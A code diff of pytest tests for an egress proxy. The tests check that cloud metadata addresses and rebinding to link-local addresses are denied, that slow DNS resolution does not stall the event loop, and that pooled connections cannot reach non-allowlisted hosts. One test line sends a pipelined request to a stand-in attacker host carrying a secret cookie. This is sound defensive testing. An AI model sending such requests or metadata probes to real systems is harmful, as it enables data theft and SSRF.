@@ -8,16 +8,12 @@ connects to exactly the vetted address (never re-resolves).
 
 import asyncio
 import socket
-import time
+import threading
 
 import pytest
 
 from services.egress_proxy.authz import decide
 from services.egress_proxy.proxy import EgressProxy
-
-#: How long the stand-in resolver blocks. Long enough that a frozen loop
-#: is unmistakable, short enough not to drag the suite.
-_LOOKUP = 0.4
 
 
 def _resolver_for(*ips):
@@ -54,8 +50,8 @@ def test_unlisted_host_denied_before_dns():
 
 def test_metadata_endpoints_denied_even_if_allowlisted():
     r = _resolver_for("93.184.216.34")
-    for host in ("metadata.google.internal", "169.254.169.254", "metadata.goog", "fd00:ec2::254"):
-        d = decide(host, 80, [host], resolver=r)
+    for host in ("metadata.google.internal", "169.254.169.254", "metadata.goog", "fd00:ec2::254", "fd20:ce::254"):
+        d = decide(host, 80, [host], resolver=r, block_private=False)
         assert not d.allowed, host
         assert "always blocked" in d.reason
 
@@ -71,6 +67,9 @@ def test_rebinding_to_link_local_denied():
     )
     assert not d.allowed
     assert "169.254" in d.reason
+    assert not decide(
+        "api.example.com", 443, ["*"], resolver=_resolver_for("fd20:ce::254"), block_private=False
+    ).allowed
 
 
 def test_private_ranges_denied_by_default_allowed_when_disabled():
@@ -190,49 +189,33 @@ def test_a_slow_resolution_does_not_stall_the_event_loop():
     internal network, and the default resolver is the blocking
     ``socket.getaddrinfo``. Deciding inline held the loop for the whole
     resolver timeout — no accepts, no progress on any in-flight tunnel.
-
-    Asserted by watching a heartbeat task rather than by racing a second
-    connection: which handler reaches the resolver first is not
-    deterministic, so a two-connection version of this test passes even
-    against the blocking call.
     """
 
     async def _run():
-        ticks = 0
-
-        async def heartbeat():
-            nonlocal ticks
-            while True:
-                await asyncio.sleep(0.01)
-                ticks += 1
+        in_lookup = threading.Event()
+        release = threading.Event()
+        released_while_resolving: list[bool] = []
 
         def _resolve(host, port):
-            time.sleep(_LOOKUP)  # stands in for an unresponsive DNS server
+            in_lookup.set()
+            released_while_resolving.append(release.wait(5))
             return [(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("127.0.0.1", port))]
 
         proxy = EgressProxy(["slow.example.com"], block_private=False, resolver=_resolve)
         server = await asyncio.start_server(proxy.handle, "127.0.0.1", 0)
         p_port = server.sockets[0].getsockname()[1]
 
-        hb = asyncio.create_task(heartbeat())
-        await asyncio.sleep(0.05)
-        before = ticks
-
         r, w = await asyncio.open_connection("127.0.0.1", p_port)
         w.write(b"CONNECT slow.example.com:443 HTTP/1.1\r\n\r\n")
         await w.drain()
-        # nothing listens on :443, so the vetted connect fails and the
-        # proxy answers 403 — all we need is for the decision to finish
+        assert await asyncio.to_thread(in_lookup.wait, 5)
+        release.set()
         assert (await r.read(4096)).startswith(b"HTTP/1.1 403")
 
-        hb.cancel()
         w.close()
         server.close()
 
-        # A frozen loop cannot tick. Half the ticks the lookup had room
-        # for is a wide margin against a loaded CI box while still being
-        # unreachable if the resolver ran inline.
-        assert ticks - before > (_LOOKUP / 0.01) / 2
+        assert released_while_resolving == [True]
 
     asyncio.run(_run())
 
@@ -259,7 +242,7 @@ def test_a_second_request_on_a_pooled_connection_never_reaches_the_first_host():
                     if not data:
                         break
                     got.append(data)
-            except asyncio.TimeoutError:
+            except TimeoutError:
                 pass
             writer.write(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nhi")
             await writer.drain()
@@ -280,9 +263,7 @@ def test_a_second_request_on_a_pooled_connection_never_reaches_the_first_host():
         await w.drain()
         # ...and immediately pipeline a second request for a host that is
         # NOT allowlisted, the way a pooling client would.
-        w.write(
-            "GET http://evil.example.net/steal HTTP/1.1\r\nHost: evil.example.net\r\nCookie: secret\r\n\r\n".encode()
-        )
+        w.write(b"GET http://evil.example.net/steal HTTP/1.1\r\nHost: evil.example.net\r\nCookie: secret\r\n\r\n")
         await w.drain()
         assert (await r.read(4096)).startswith(b"HTTP/1.1 200")
         w.close()
